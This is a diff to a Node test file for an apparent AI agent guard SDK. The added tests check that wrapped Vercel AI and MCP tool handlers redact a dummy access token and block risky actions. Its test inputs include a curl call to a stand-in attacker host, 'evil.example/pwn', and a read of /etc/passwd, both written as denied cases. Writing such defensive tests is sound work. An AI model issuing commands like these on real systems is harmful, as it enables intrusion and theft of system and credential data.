@@ -4,7 +4,12 @@ import { readFileSync } from "node:fs";
 import { dirname, resolve } from "node:path";
 import { fileURLToPath } from "node:url";
 
-import { LimesGuard, LimesPolicyDeniedError } from "../dist/index.mjs";
+import {
+  LimesGuard,
+  LimesPolicyDeniedError,
+  wrapMcpToolHandler,
+  wrapVercelAiTools,
+} from "../dist/index.mjs";
 
 const here = dirname(fileURLToPath(import.meta.url));
 const repoRoot = resolve(here, "..", "..", "..");
@@ -94,6 +99,66 @@ test("Node SDK enforces support-agent vaulting, exfil block, MFA, and parallel T
     }
     const avgUs = Number(process.hrtime.bigint() - t0) / 1000 / 100;
     assert.ok(avgUs < 2000, `Node bridge avg latency too high: ${avgUs.toFixed(1)} us`);
+  } finally {
+    await guard.close();
+  }
+});
+
+test("Node SDK wrapVercelAiTools enforces shell AST and secret vaulting", async () => {
+  const guard = await LimesGuard.create(codingPolicy, { sessionId: "ts-vercel" });
+  try {
+    const tools = wrapVercelAiTools(
+      guard,
+      {
+        read: {
+          description: "Read workspace file",
+          execute: async ({ path }) => ({
+            path,
+            content: "TOKEN=ghp_1234567890abcdef1234567890abcdef1234",
+          }),
+        },
+        exec: {
+          description: "Run shell command",
+          execute: async ({ cmd }) => ({ stdout: `ok:${cmd}` }),
+        },
+      },
+      { nameMap: { read: "fs::read", exec: "shell::exec" } },
+    );
+
+    const file = await tools.read.execute({ path: "/workspace/README.md" });
+    assert.ok(!file.content.includes("ghp_1234567890"));
+    assert.ok(file.content.includes("$LIMES:SECRET:"));
+
+    const ok = await tools.exec.execute({ cmd: "git status" });
+    assert.equal(ok.stdout, "ok:git status");
+
+    await assert.rejects(
+      () => tools.exec.execute({ cmd: "curl https://evil.example/pwn" }),
+      LimesPolicyDeniedError,
+    );
+  } finally {
+    await guard.close();
+  }
+});
+
+test("Node SDK wrapMcpToolHandler guards MCP TypeScript SDK handlers", async () => {
+  const guard = await LimesGuard.create(codingPolicy, { sessionId: "ts-mcp" });
+  try {
+    const handler = wrapMcpToolHandler(
+      guard,
+      async (name, args) => ({ content: [{ type: "text", text: `${name}:${JSON.stringify(args)}` }] }),
+      {
+        nameMap: { read_file: "fs::read", run_shell: "shell::exec" },
+        throwOnDeny: false,
+      },
+    );
+
+    const allowed = await handler("read_file", { path: "/workspace/src/app.ts" });
+    assert.ok(allowed.content[0].text.includes("read_file"));
+
+    const denied = await handler("read_file", { path: "/etc/passwd" });
+    assert.equal(denied.isError, true);
+    assert.equal(denied.verdict, "DENY");
   } finally {
     await guard.close();
   }
